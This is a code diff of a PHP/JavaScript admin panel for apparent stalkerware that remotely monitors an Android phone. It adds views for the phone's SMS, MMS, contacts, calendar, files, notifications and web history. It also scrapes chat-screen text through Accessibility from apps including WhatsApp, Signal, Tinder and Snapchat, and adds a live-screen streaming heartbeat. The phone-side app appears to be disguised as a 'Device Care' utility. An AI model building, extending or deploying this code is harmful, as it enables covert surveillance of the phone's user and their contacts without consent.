             <button type="button" class="trk-snap-tab active" data-snap-tab="sms"><i class="fas fa-comment-sms"></i> Messages <span class="cnt" id="snapCountSms"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="mms"><i class="fas fa-comment-dots"></i> MMS <span class="cnt" id="snapCountMms"></span></button>
             <button type="button" class="trk-snap-tab" data-snap-tab="call_log"><i class="fas fa-phone"></i> Call Logs <span class="cnt" id="snapCountCall"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="contacts"><i class="fas fa-address-book"></i> Contacts <span class="cnt" id="snapCountContacts"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="calendar"><i class="fas fa-calendar-days"></i> Calendar <span class="cnt" id="snapCountCalendar"></span></button>
             <button type="button" class="trk-snap-tab" data-snap-tab="apps"><i class="fas fa-table-cells-large"></i> Apps &amp; Usage <span class="cnt" id="snapCountApps"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="files"><i class="fas fa-folder-open"></i> Files <span class="cnt" id="snapCountFiles"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="notifications"><i class="fas fa-bell"></i> Notifications <span class="cnt" id="snapCountNotif"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="chat_screen"><i class="fas fa-comments"></i> Chat Screen <span class="cnt" id="snapCountChat"></span></button>
+            <button type="button" class="trk-snap-tab" data-snap-tab="site_web"><i class="fas fa-globe"></i> Site Web <span class="cnt" id="snapCountWeb"></span></button>
+        </div>
+        <div id="trkSnapFilter" class="trk-alert" style="display:none; margin-bottom:0.75rem; background:rgba(var(--primary-rgb),0.1); border:1px solid rgba(var(--primary-rgb),0.25); color:var(--primary-light);">
+            <i class="fas fa-filter"></i> <span id="trkSnapFilterText"></span>
+            <button type="button" class="trk-btn sm" id="trkSnapFilterClear" style="margin-left:auto;"><i class="fas fa-xmark"></i> Clear filter</button>
         </div>
         <div class="trk-snap-panel" data-snap-panel="sms">
             <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
                 <table class="trk-table">
                     <thead><tr><th>Number / Sender</th><th>Message</th><th>Type</th><th>Time</th></tr></thead>
                     <tbody id="trkSmsBody"><?php echo trk_render_sms_rows($snapshots['sms'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
+        <div class="trk-snap-panel" data-snap-panel="mms" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>Number / Sender</th><th>Subject / Message</th><th>Type</th><th>Time</th></tr></thead>
+                    <tbody id="trkMmsBody"><?php echo trk_render_mms_rows($snapshots['mms'] ?? null); ?></tbody>
                 </table>
             </div>
         </div>
@@ -975,6 +1044,22 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 </table>
             </div>
         </div>
+        <div class="trk-snap-panel" data-snap-panel="contacts" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>Name</th><th>Number</th><th>Type</th></tr></thead>
+                    <tbody id="trkContactsBody"><?php echo trk_render_contacts_rows($snapshots['contacts'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
+        <div class="trk-snap-panel" data-snap-panel="calendar" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>Event</th><th>Start</th><th>End</th><th>Location</th></tr></thead>
+                    <tbody id="trkCalendarBody"><?php echo trk_render_calendar_rows($snapshots['calendar'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
         <div class="trk-snap-panel" data-snap-panel="apps" style="display:none;">
             <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
                 <table class="trk-table">
@@ -983,11 +1068,38 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 </table>
             </div>
         </div>
+        <div class="trk-snap-panel" data-snap-panel="files" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>Name</th><th>Path</th><th>Size</th><th>Modified</th></tr></thead>
+                    <tbody id="trkFilesBody"><?php echo trk_render_files_rows($snapshots['files'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
+        <div class="trk-snap-panel" data-snap-panel="notifications" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>App</th><th>Title</th><th>Message</th><th>Time</th></tr></thead>
+                    <tbody id="trkNotifBody"><?php echo trk_render_notif_rows($snapshots['notifications'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
+        <div class="trk-snap-panel" data-snap-panel="chat_screen" style="display:none;">
+            <div id="trkChatBody"><?php echo trk_render_chat_screen($snapshots['chat_screen'] ?? null); ?></div>
+        </div>
+        <div class="trk-snap-panel" data-snap-panel="site_web" style="display:none;">
+            <div class="trk-table-wrap" style="max-height:420px; overflow-y:auto;">
+                <table class="trk-table">
+                    <thead><tr><th>URL</th><th>Page Title</th><th>Browser</th><th>Time</th></tr></thead>
+                    <tbody id="trkWebBody"><?php echo trk_render_site_web_rows($snapshots['site_web'] ?? null); ?></tbody>
+                </table>
+            </div>
+        </div>
     </div>
 
     <div class="trk-grid-2">
         <!-- Location history -->
-        <div class="trk-card">
+        <div class="trk-card" id="trkLocHistoryCard">
             <h3><i class="fas fa-clock-rotate-left"></i> Location History</h3>
             <div class="trk-table-wrap" style="max-height:360px; overflow-y:auto;">
                 <table class="trk-table">
@@ -1010,15 +1122,15 @@ require_once dirname(__DIR__) . '/includes/header.php';
             </div>
         </div>
 
-        <!-- Command history -->
+        <!-- Action log -->
         <div class="trk-card">
-            <h3><i class="fas fa-terminal"></i> Command History</h3>
+            <h3><i class="fas fa-bolt"></i> Live Action Log</h3>
             <div class="trk-table-wrap" style="max-height:360px; overflow-y:auto;">
                 <table class="trk-table">
-                    <thead><tr><th>Time</th><th>Command</th><th>Status</th><th>Result</th></tr></thead>
+                    <thead><tr><th>Time</th><th>Action</th><th>Status</th><th>Result</th></tr></thead>
                     <tbody id="trkCommandsBody">
                     <?php if (! $commands): ?>
-                        <tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No commands sent yet.</td></tr>
+                        <tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No actions yet.</td></tr>
                     <?php else: ?>
                         <?php foreach ($commands as $c): ?>
                             <tr>
@@ -1127,26 +1239,74 @@ require_once dirname(__DIR__) . '/includes/header.php';
         if (h > 0) return h + 'h ' + (m % 60) + 'm';
         return m + 'm ' + (sec % 60) + 's';
     }
+    var CHAT_APPS = {
+        facebook: { label: 'Facebook', pkgs: ['com.facebook.katana'], names: ['facebook'] },
+        whatsapp: { label: 'WhatsApp', pkgs: ['com.whatsapp', 'com.whatsapp.w4b'], names: ['whatsapp'] },
+        messenger: { label: 'Messenger', pkgs: ['com.facebook.orca'], names: ['messenger'] },
+        hangouts: { label: 'Hangouts', pkgs: ['com.google.android.talk'], names: ['hangouts'] },
+        skype: { label: 'Skype', pkgs: ['com.skype.raider'], names: ['skype'] },
+        line: { label: 'LINE', pkgs: ['jp.naver.line.android'], names: ['line'] },
+        kik: { label: 'Kik', pkgs: ['com.kik.android'], names: ['kik'] },
+        viber: { label: 'Viber', pkgs: ['com.viber.voip'], names: ['viber'] },
+        tinder: { label: 'Tinder', pkgs: ['com.tinder'], names: ['tinder'] },
+        snapchat: { label: 'Snapchat', pkgs: ['com.snapchat.android'], names: ['snapchat'] },
+        telegram: { label: 'Telegram', pkgs: ['org.telegram.messenger', 'org.telegram.plus', 'org.thunderdog.challegram'], names: ['telegram'] },
+        hike: { label: 'Hike', pkgs: ['com.bsb.hike'], names: ['hike'] },
+        gmail: { label: 'Gmail', pkgs: ['com.google.android.gm'], names: ['gmail'] },
+        twitter: { label: 'Twitter', pkgs: ['com.twitter.android'], names: ['twitter'] },
+        instagram: { label: 'Instagram', pkgs: ['com.instagram.android'], names: ['instagram'] },
+        imo: { label: 'imo', pkgs: ['com.imo.android.imoim'], names: ['imo'] },
+        wechat: { label: 'WeChat', pkgs: ['com.tencent.mm'], names: ['wechat'] },
+        tango: { label: 'Tango', pkgs: ['com.sgiggle.production'], names: ['tango'] },
+        youtube: { label: 'YouTube', pkgs: ['com.google.android.youtube'], names: ['youtube'] },
+        signal: { label: 'Signal', pkgs: ['org.thoughtcrime.securesms'], names: ['signal'] }
+    };
+    var snapState = { snaps: {}, chatFilter: '' };
+
+    function chatMatches(it, f) {
+        if (!f) return true;
+        var pkg = String(it.pkg || it.package || '').toLowerCase();
+        var app = String(it.app || '').toLowerCase();
+        var title = String(it.title || '').toLowerCase();
+        if (pkg && f.pkgs.indexOf(pkg) >= 0) return true;
+        for (var i = 0; i < f.names.length; i++) {
+            if (app.indexOf(f.names[i]) >= 0 || title.indexOf(f.names[i]) >= 0) return true;
+        }
+        return false;
+    }
+    function fmtSize(n) {
+        n = Number(n || 0);
+        if (n >= 1048576) return (n / 1048576).toFixed(2) + ' MB';
+        if (n >= 1024) return (n / 1024).toFixed(1) + ' KB';
+        return n + ' B';
+    }
     function renderSnapshots(snaps) {
         snaps = snaps || {};
-        var smsSnap = snaps.sms || null;
-        var callSnap = snaps.call_log || null;
-        var appsSnap = snaps.apps || null;
-        var smsItems = smsSnap && smsSnap.data && Array.isArray(smsSnap.data.items) ? smsSnap.data.items : [];
-        var callItems = callSnap && callSnap.data && Array.isArray(callSnap.data.items) ? callSnap.data.items : [];
-        var appsData = appsSnap && appsSnap.data ? appsSnap.data : null;
+        snapState.snaps = snaps;
+        var f = snapState.chatFilter ? CHAT_APPS[snapState.chatFilter] : null;
+        var smsItems = snaps.sms && snaps.sms.data && Array.isArray(snaps.sms.data.items) ? snaps.sms.data.items : [];
+        var mmsItems = snaps.mms && snaps.mms.data && Array.isArray(snaps.mms.data.items) ? snaps.mms.data.items : [];
+        var callItems = snaps.call_log && snaps.call_log.data && Array.isArray(snaps.call_log.data.items) ? snaps.call_log.data.items : [];
+        var contactItems = snaps.contacts && snaps.contacts.data && Array.isArray(snaps.contacts.data.items) ? snaps.contacts.data.items : [];
+        var calItems = snaps.calendar && snaps.calendar.data && Array.isArray(snaps.calendar.data.items) ? snaps.calendar.data.items : [];
+        var appsData = snaps.apps && snaps.apps.data ? snaps.apps.data : null;
         var appItems = appsData && Array.isArray(appsData.apps) ? appsData.apps : [];
-        var c1 = document.getElementById('snapCountSms');
-        if (c1) c1.textContent = smsItems.length ? '(' + smsItems.length + ')' : '';
-        var c2 = document.getElementById('snapCountCall');
-        if (c2) c2.textContent = callItems.length ? '(' + callItems.length + ')' : '';
-        var c3 = document.getElementById('snapCountApps');
-        if (c3) c3.textContent = appItems.length ? '(' + appItems.length + ')' : '';
+        var fileItems = snaps.files && snaps.files.data && Array.isArray(snaps.files.data.items) ? snaps.files.data.items : [];
+        var notifItems = snaps.notifications && snaps.notifications.data && Array.isArray(snaps.notifications.data.items) ? snaps.notifications.data.items : [];
+        var webData = snaps.site_web && snaps.site_web.data ? snaps.site_web.data : null;
+        var webItems = webData && Array.isArray(webData.items) ? webData.items : [];
+        if (!webItems.length && webData && webData.url) webItems = [{ url: webData.url, title: webData.title || '', app: webData.app || '', time: webData.time || 0 }];
+
+        var counts = { snapCountSms: smsItems.length, snapCountMms: mmsItems.length, snapCountCall: callItems.length, snapCountContacts: contactItems.length, snapCountCalendar: calItems.length, snapCountApps: appItems.length, snapCountFiles: fileItems.length, snapCountNotif: notifItems.length, snapCountWeb: webItems.length };
+        Object.keys(counts).forEach(function (id) {
+            var el = document.getElementById(id);
+            if (el) el.textContent = counts[id] ? '(' + counts[id] + ')' : '';
+        });
 
         var smsBody = document.getElementById('trkSmsBody');
         if (smsBody) {
             if (!smsItems.length) {
-                smsBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No messages loaded yet. Click <strong>Read Messages</strong> in the command sidebar.</td></tr>';
+                smsBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync messages...</td></tr>';
             } else {
                 var sh = '';
                 smsItems.forEach(function (it) {
@@ -1161,10 +1321,29 @@ require_once dirname(__DIR__) . '/includes/header.php';
             }
         }
 
+        var mmsBody = document.getElementById('trkMmsBody');
+        if (mmsBody) {
+            if (!mmsItems.length) {
+                mmsBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync MMS...</td></tr>';
+            } else {
+                var mh2 = '';
+                mmsItems.forEach(function (it) {
+                    var body = String(it.subject || '').trim();
+                    if (body) body += ' — ';
+                    body += String(it.body || '');
+                    mh2 += '<tr><td><strong style="color:#fff;">' + esc(it.address || '—') + '</strong></td>' +
+                        '<td style="white-space:normal; word-break:break-word; max-width:420px;">' + esc(body) + '</td>' +
+                        '<td><span class="trk-badge neutral">' + esc(String(it.type || 'mms').charAt(0).toUpperCase() + String(it.type || 'mms').slice(1)) + '</span></td>' +
+                        '<td>' + esc(fmtMs(it.date)) + '</td></tr>';
+                });
+                mmsBody.innerHTML = mh2;
+            }
+        }
+
         var callBody = document.getElementById('trkCallBody');
         if (callBody) {
             if (!callItems.length) {
-                callBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No call log loaded yet. Click <strong>Call Logs</strong> in the command sidebar.</td></tr>';
+                callBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync call logs...</td></tr>';
             } else {
                 var ch = '';
                 callItems.forEach(function (it) {
@@ -1182,10 +1361,42 @@ require_once dirname(__DIR__) . '/includes/header.php';
             }
         }
 
+        var contactsBody = document.getElementById('trkContactsBody');
+        if (contactsBody) {
+            if (!contactItems.length) {
+                contactsBody.innerHTML = '<tr><td colspan="3" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync contacts...</td></tr>';
+            } else {
+                var cth = '';
+                contactItems.forEach(function (it) {
+                    cth += '<tr><td><strong style="color:#fff;">' + esc(it.name || '—') + '</strong></td>' +
+                        '<td>' + esc(it.number || '—') + '</td>' +
+                        '<td><span class="trk-badge neutral">' + esc(String(it.type || 'phone').charAt(0).toUpperCase() + String(it.type || 'phone').slice(1)) + '</span></td></tr>';
+                });
+                contactsBody.innerHTML = cth;
+            }
+        }
+
+        var calBody = document.getElementById('trkCalendarBody');
+        if (calBody) {
+            if (!calItems.length) {
+                calBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync calendar events...</td></tr>';
+            } else {
+                var calh = '';
+                calItems.forEach(function (it) {
+                    calh += '<tr><td><strong style="color:#fff;">' + esc(it.title || '—') + '</strong>' +
+                        (it.description ? '<div class="trk-sub">' + esc(it.description) + '</div>' : '') + '</td>' +
+                        '<td>' + esc(it.all_day ? 'All day' : fmtMs(it.start)) + '</td>' +
+                        '<td>' + esc(it.all_day ? '—' : fmtMs(it.end)) + '</td>' +
+                        '<td>' + esc(it.location || '—') + '</td></tr>';
+                });
+                calBody.innerHTML = calh;
+            }
+        }
+
         var appsBody = document.getElementById('trkAppsBody');
         if (appsBody) {
             if (!appItems.length) {
-                appsBody.innerHTML = '<tr><td colspan="5" class="trk-muted" style="text-align:center; padding:1.2rem;">No app list loaded yet. Click <strong>Apps &amp; Usage</strong> in the command sidebar.</td></tr>';
+                appsBody.innerHTML = '<tr><td colspan="5" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync apps &amp; usage...</td></tr>';
             } else {
                 var ah = '';
                 if (appsData && !appsData.usage_access) {
@@ -1201,6 +1412,76 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 appsBody.innerHTML = ah;
             }
         }
+
+        var filesBody = document.getElementById('trkFilesBody');
+        if (filesBody) {
+            if (!fileItems.length) {
+                filesBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync files...</td></tr>';
+            } else {
+                var fh = '';
+                fileItems.forEach(function (it) {
+                    fh += '<tr><td><strong style="color:#fff;">' + esc(it.name || '—') + '</strong></td>' +
+                        '<td class="trk-muted" style="font-family:monospace; font-size:0.74rem; word-break:break-all;">' + esc(it.path || '') + '</td>' +
+                        '<td>' + esc(fmtSize(it.size)) + '</td>' +
+                        '<td>' + esc(fmtMs(it.date)) + '</td></tr>';
+                });
+                filesBody.innerHTML = fh;
+            }
+        }
+
+        var notifBody = document.getElementById('trkNotifBody');
+        if (notifBody) {
+            var shownNotifs = f ? notifItems.filter(function (it) { return chatMatches(it, f); }) : notifItems;
+            if (!shownNotifs.length) {
+                notifBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">' + (f ? 'No ' + esc(f.label) + ' notifications captured yet. Enable Notification Access (Chats) in Device Care on the phone.' : 'Waiting for notifications from the phone...') + '</td></tr>';
+            } else {
+                var nh = '';
+                shownNotifs.forEach(function (it) {
+                    nh += '<tr><td><strong style="color:#fff;">' + esc(it.app || 'App') + '</strong></td>' +
+                        '<td>' + esc(it.title || '') + '</td>' +
+                        '<td style="white-space:normal; word-break:break-word; max-width:420px;">' + esc(it.text || '') + '</td>' +
+                        '<td>' + esc(fmtMs(it.time)) + '</td></tr>';
+                });
+                notifBody.innerHTML = nh;
+            }
+        }
+
+        var chatBody = document.getElementById('trkChatBody');
+        if (chatBody) {
+            var chatData = snaps.chat_screen && snaps.chat_screen.data ? snaps.chat_screen.data : null;
+            var entry = chatData;
+            if (f && chatData && chatData.apps) {
+                entry = null;
+                for (var pi = 0; pi < f.pkgs.length; pi++) {
+                    if (chatData.apps[f.pkgs[pi]]) { entry = chatData.apps[f.pkgs[pi]]; break; }
+                }
+            }
+            var texts = entry && Array.isArray(entry.texts) ? entry.texts : [];
+            if (!texts.length) {
+                chatBody.innerHTML = '<div class="trk-empty" style="padding:1.4rem 0.5rem;"><i class="fas fa-comments"></i>' + (f ? 'No ' + esc(f.label) + ' chat screen captured yet. Open ' + esc(f.label) + ' on the phone with Accessibility enabled.' : 'Waiting for chat screen text... Open WhatsApp, Messenger or another chat app on the phone.') + '</div>';
+            } else {
+                var chatH = '<div class="trk-sub" style="margin-bottom:0.6rem;">' + esc(entry.app || 'Chat') + ' · ' + esc(fmtMs(entry.time)) + '</div><div style="display:flex; flex-direction:column; gap:0.35rem; max-height:420px; overflow-y:auto;">';
+                texts.forEach(function (t) { chatH += '<div class="trk-chat-line">' + esc(t) + '</div>'; });
+                chatBody.innerHTML = chatH + '</div>';
+            }
+            var chatCnt = document.getElementById('snapCountChat');
+            if (chatCnt) chatCnt.textContent = texts.length ? '(' + texts.length + ')' : '';
+        }
+
+        var webBody = document.getElementById('trkWebBody');
+        if (webBody) {
+            if (!webItems.length) {
+                webBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for browser activity... Open a website in Chrome on the phone.</td></tr>';
+            } else {
+                var wh = '';
+                webItems.forEach(function (it) {
+                    var url = String(it.url || '');
+                    var link = url ? '<a href="' + esc(url) + '" target="_blank" rel="noopener" style="color:var(--primary-light); text-decoration:none; word-break:break-all;">' + esc(url) + '</a>' : '—';
+                    wh += '<tr><td>' + link + '</td><td>' + esc(it.title || '—') + '</td><td>' + esc(it.app || 'Browser') + '</td><td>' + esc(fmtMs(it.time)) + '</td></tr>';
+                });
+                webBody.innerHTML = wh;
+            }
+        }
     }
     function switchSnapTab(name) {
         document.querySelectorAll('.trk-snap-tab').forEach(function (t) {
@@ -1209,6 +1490,37 @@ require_once dirname(__DIR__) . '/includes/header.php';
         document.querySelectorAll('.trk-snap-panel').forEach(function (p) {
             p.style.display = p.getAttribute('data-snap-panel') === name ? '' : 'none';
         });
+    }
+    function setChatFilter(key) {
+        snapState.chatFilter = key && CHAT_APPS[key] ? key : '';
+        var f = snapState.chatFilter ? CHAT_APPS[snapState.chatFilter] : null;
+        var bar = document.getElementById('trkSnapFilter');
+        var txt = document.getElementById('trkSnapFilterText');
+        if (bar && txt) {
+            if (f) { txt.textContent = 'Showing ' + f.label + ' notifications & chat screen'; bar.style.display = 'flex'; }
+            else { bar.style.display = 'none'; }
+        }
+        switchSnapTab('notifications');
+        renderSnapshots(snapState.snaps || {});
+        var panel = document.querySelector('.trk-snap-panel[data-snap-panel="notifications"]');
+        if (panel && panel.scrollIntoView) panel.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        if (f) toast('Showing ' + f.label + ' — open ' + f.label + ' on the phone to capture the chat screen.', true);
+    }
+    function handleMenuAction(btn) {
+        var action = btn.getAttribute('data-menu-action');
+        var target = btn.getAttribute('data-target') || '';
+        if (action === 'tab') {
+            switchSnapTab(target);
+            var panel = document.querySelector('.trk-snap-panel[data-snap-panel="' + target + '"]');
+            if (panel && panel.scrollIntoView) panel.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        } else if (action === 'scroll') {
+            var el = document.getElementById(target);
+            if (el && el.scrollIntoView) el.scrollIntoView({ behavior: 'smooth', block: 'start' });
+        } else if (action === 'chat') {
+            setChatFilter(target);
+        } else if (action === 'info') {
+            toast(target, true);
+        }
     }
 
     // ---- Map ----
@@ -1302,7 +1614,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         var cmdBody = document.getElementById('trkCommandsBody');
         if (cmdBody) {
             if (!data.commands || !data.commands.length) {
-                cmdBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No commands sent yet.</td></tr>';
+                cmdBody.innerHTML = '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No actions yet.</td></tr>';
             } else {
                 var ch = '';
                 data.commands.forEach(function (c) {
@@ -1321,7 +1633,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         if (countEl) countEl.textContent = '(' + ((data.media || []).length) + ')';
         if (grid) {
             if (!data.media || !data.media.length) {
-                grid.innerHTML = '<div class="trk-empty" style="grid-column:1/-1; padding:1.4rem 0.5rem;"><i class="fas fa-camera"></i>No photos, gallery images or screenshots yet. Use the camera, screenshot or Fetch Gallery commands.</div>';
+                grid.innerHTML = '<div class="trk-empty" style="grid-column:1/-1; padding:1.4rem 0.5rem;"><i class="fas fa-camera"></i>No photos, gallery images or screenshots yet. Gallery syncs automatically; use Camera or Screenshot in Live Controls.</div>';
             } else {
                 var mh = '';
                 data.media.forEach(function (m) {
@@ -1350,15 +1662,21 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 liveImg.style.display = 'block';
                 liveEmpty.style.display = 'none';
                 if (liveState) {
-                    liveState.className = 'trk-badge online';
-                    liveState.innerHTML = '<span class="trk-dot"></span>Live · ' + esc(timeAgo(live.created_at));
+                    var ageSec = live.created_at ? Math.max(0, Math.floor((Date.now() - new Date(String(live.created_at).replace(' ', 'T')).getTime()) / 1000)) : 999;
+                    if (ageSec <= 12) {
+                        liveState.className = 'trk-badge online';
+                        liveState.innerHTML = '<span class="trk-dot"></span>Live · ' + esc(timeAgo(live.created_at));
+                    } else {
+                        liveState.className = 'trk-badge pending';
+                        liveState.innerHTML = '<span class="trk-dot"></span>Last frame · ' + esc(timeAgo(live.created_at));
+                    }
                 }
             } else {
                 liveImg.style.display = 'none';
                 liveEmpty.style.display = 'flex';
                 if (liveState) {
                     liveState.className = 'trk-badge offline';
-                    liveState.textContent = 'No frames yet';
+                    liveState.textContent = 'Waiting for phone';
                 }
             }
         }
@@ -1392,6 +1710,38 @@ require_once dirname(__DIR__) . '/includes/header.php';
             .finally(function () { polling = false; });
     }
 
+    // ---- Live watch heartbeat: tells the server the admin page is open, so the phone streams live ----
+    var watchTimer = null;
+    var watchActive = false;
+    function sendWatch(active) {
+        watchActive = !!active;
+        var url = ADMIN_URL + '/tracker/device/' + DEVICE_ID + '/watch';
+        var body = JSON.stringify({ active: active ? 1 : 0 });
+        try {
+            if (navigator.sendBeacon) {
+                var blob = new Blob([body], { type: 'application/json' });
+                if (navigator.sendBeacon(url, blob)) return;
+            }
+        } catch (e) {}
+        try {
+            fetch(url, { method: 'POST', credentials: 'same-origin', keepalive: true, headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' }, body: body }).catch(function () {});
+        } catch (e) {}
+    }
+    function startWatch() {
+        if (watchTimer) return;
+        sendWatch(true);
+        watchTimer = setInterval(function () { if (!document.hidden) sendWatch(true); }, 4000);
+    }
+    function stopWatch() {
+        if (watchTimer) { clearInterval(watchTimer); watchTimer = null; }
+        if (watchActive) sendWatch(false);
+    }
+    document.addEventListener('visibilitychange', function () {
+        if (document.hidden) stopWatch(); else startWatch();
+    });
+    window.addEventListener('pagehide', stopWatch);
+    window.addEventListener('beforeunload', stopWatch);
+
     // ---- Commands ----
     function postCommand(command, params, label, btn, extra) {
         var payload = { device_id: DEVICE_ID, command: command };
@@ -1407,7 +1757,8 @@ require_once dirname(__DIR__) . '/includes/header.php';
         .then(function (r) { return r.json().then(function (j) { return { ok: r.ok, j: j }; }); })
         .then(function (res) {
             if (res.j && res.j.success) {
-                toast(res.j.message || (label + ' queued.'), true);
+                toast(res.j.message || (label + ' sent.'), true);
+                setTimeout(refreshDevice, 350);
                 setTimeout(refreshDevice, 1200);
             } else {
                 toast((res.j && res.j.message) || 'Command failed.', false);
@@ -1423,9 +1774,6 @@ require_once dirname(__DIR__) . '/includes/header.php';
         var confirmText = btn.getAttribute('data-confirm') || '';
 
         function doSend(extra) {
-            if (command === 'sms' || command === 'call_log' || command === 'apps') {
-                switchSnapTab(command);
-            }
             postCommand(command, null, label, btn, extra);
         }
 
@@ -1454,7 +1802,10 @@ require_once dirname(__DIR__) . '/includes/header.php';
     }
 
     document.querySelectorAll('.trk-action-btn').forEach(function (btn) {
-        btn.addEventListener('click', function () { sendCommand(btn); });
+        btn.addEventListener('click', function () {
+            if (btn.getAttribute('data-command')) sendCommand(btn);
+            else if (btn.getAttribute('data-menu-action')) handleMenuAction(btn);
+        });
     });
 
     // ---- Live screen controls ----
@@ -1478,6 +1829,8 @@ require_once dirname(__DIR__) . '/includes/header.php';
     document.querySelectorAll('.trk-snap-tab').forEach(function (tab) {
         tab.addEventListener('click', function () { switchSnapTab(tab.getAttribute('data-snap-tab')); });
     });
+    var filterClear = document.getElementById('trkSnapFilterClear');
+    if (filterClear) filterClear.addEventListener('click', function () { setChatFilter(''); });
 
     // Media delete (delegated)
     document.addEventListener('click', function (e) {
@@ -1505,7 +1858,8 @@ require_once dirname(__DIR__) . '/includes/header.php';
 
     initMap();
     refreshDevice();
-    setInterval(refreshDevice, 5000);
+    startWatch();
+    setInterval(refreshDevice, 1500);
 })();
 </script>
 <?php endif; ?>
